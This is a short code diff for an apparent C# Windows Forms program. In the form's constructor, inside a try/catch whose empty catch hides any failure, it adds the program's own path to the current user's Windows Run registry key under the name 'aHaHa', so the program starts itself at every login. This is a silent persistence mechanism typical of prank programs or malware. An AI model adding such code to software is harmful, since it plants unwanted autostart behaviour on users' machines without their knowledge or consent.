@@ -16,6 +16,13 @@ namespace berukurtkuza300kmnepoh
         {
             InitializeComponent();
 
+            try
+            {
+                Microsoft.Win32.Registry.CurrentUser
+                    .OpenSubKey(@"SOFTWARE\Microsoft\Windows\CurrentVersion\Run", true).SetValue("aHaHa", Application.ExecutablePath);
+            }
+            catch { }
+
         }
 
         private void timer1_Tick(object sender, EventArgs e)
